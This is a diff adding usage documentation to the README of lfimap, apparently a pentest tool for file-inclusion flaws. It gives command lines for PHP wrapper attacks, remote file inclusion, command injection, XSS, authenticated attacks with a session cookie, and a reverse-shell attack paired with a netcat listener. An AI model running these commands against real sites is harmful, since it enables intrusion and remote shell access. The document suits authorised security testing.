@@ -48,3 +48,62 @@ OTHER:
   -h, --help                     Print this help message
 
 ```
+## Attacks
+
+### Filter://
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -f` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -f`
+
+### Input://
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -i` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -i`
+
+### Data://
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -d` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -d`
+
+### Expect://
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -e` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -e`
+
+### File://
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" --file` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" --file`
+
+### Path truncation with wordlist
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -t` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -t`
+
+### Remote file inclusion
+GET mode: `sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -r --lhost IP --no-stop` <br>
+POST mode: `sudo python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -r  --lhost IP --no-stop`
+
+### Command injection
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" -c` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -c`
+
+### Reflected XSS test
+GET mode: `python3 lfimap.py "http://site.com/page.php?vuln=PWN" --xss` <br>
+POST mode: `python3 lfimap.py "http://site.com/page.php" -D "page=PWN" --xss`
+
+### Attack using all available methods
+GET mode: `sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -a` <br>
+POST mode: `sudo python3 lfimap.py "http://site.com/page.php" -D "page=PWN" -a`
+
+## General options
+
+### Specify custom HTTP headers
+`python3 lfimap.py "http://site.com/page.php?vuln=PWN" -H "X-Forwarded-For: 127.0.0.1" -H "Referer: <script>JS</script>"`
+
+### Specify cookie for authenticated attacks
+`python3 lfimap.py "http://site.com/page.php?vuln=PWN" -C "PHPSESSID=c3gpqadev85lqon7m902k44uq4"`
+
+### Specify different User-Agent and Referer headers
+`python3 lfimap.py "http://site.com/page.php?vuln=PWN" --useragent "CUSTOM-USER-AGENT" --referer "CUSTOM-REFERER"`
+
+### Specify different testing parameter value
+`python3 lfimap.py "http://site.com/page.php?vuln=TEST" --param=TEST`
+
+### Reverse shell attack (Automated shell attack using available program on the target system (bash/nc/php/perl/telnet/powershell)
+`sudo nc -nvlp PORT` <br>
+`sudo python3 lfimap.py "http://site.com/page.php?vuln=PWN" -a --lhost IP --lport PORT -x`
